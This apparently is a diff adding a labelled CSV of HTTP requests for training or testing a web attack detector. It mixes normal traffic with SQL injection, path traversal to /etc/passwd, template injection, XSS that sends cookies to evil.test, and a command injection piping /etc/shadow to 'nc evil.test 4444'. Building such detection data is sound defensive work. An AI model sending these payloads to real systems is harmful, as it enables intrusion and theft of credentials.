@@ -1,0 +1,169 @@
+Full_HTTP_Request,Label
+"GET /shop/search?q=wireless+headphones&sort=price_asc&page=2 HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+
+",normal
+"POST /account/login HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 46
+
+username=mariam.hassan&password=Tr0ub4dor%263",normal
+"PUT /api/orders/58213/address HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+Content-Type: application/json
+Content-Length: 101
+
+{""street"":""14 Nile Corniche"",""city"":""Cairo"",""postal_code"":""11511"",""country"":""EG"",""notes"":""Ring twice""}",normal
+"POST /account/login HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+
+username=admin'--&password=' OR '1'='1' --",sql_injection
+"GET /products/view?id=7+UNION+SELECT+username,password_hash,NULL+FROM+users-- HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+
+",sql_injection
+"GET /blog/comments?author=<script>document.location='http://evil.test/c?'+document.cookie</script> HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+
+",cross_site_scripting
+"GET /download?file=../../../../etc/passwd HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+
+",path_traversal
+"POST /tools/ping HTTP/1.1
+Host: shop.example.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+
+host=127.0.0.1;cat /etc/shadow | nc evil.test 4444",os_command_injection
+"GET / HTTP/1.1
+Host: www.example-news.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+
+",normal
+"GET /blog/2021/05/14/hello-world/ HTTP/1.1
+Host: blog.example.test
+User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Referer: http://blog.example.test/blog/
+Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c
+
+",normal
+"GET /blog/2021/05%27%29+UNION+ALL+SELECT+NULL%2CNULL%2CNULL%2CNULL%2CNULL--+-/14/hello-world/ HTTP/1.1
+Host: blog.example.test
+User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c
+
+",sql_injection
+"GET /blog%22+and+0+in+%28select+sleep%2810%29+%29+--+/2021/05/14/hello-world/ HTTP/1.1
+Host: blog.example.test
+User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c
+
+",sql_injection
+"GET /static/..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.1
+Host: blog.example.test
+User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Cookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c
+
+",path_traversal
+"GET /account/profile HTTP/1.1
+Host: www.example-news.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Cookie: session=8c3f2a91d4e74b0e; display_name=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+
+",cross_site_scripting
+"GET /account/profile HTTP/1.1
+Host: www.example-news.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Cookie: session=8c3f2a91d4e74b0e; uid=1%7cping%20-n%2021%20127.0.0.1%7c
+
+",os_command_injection
+"GET / HTTP/1.1
+Host: www.example-news.test
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Cookie: session=8c3f2a91d4e74b0e; lang=en%7B%7B7*7%7D%7D; greeting=%24%7B7*7%7D
+
+",server_side_template_injection
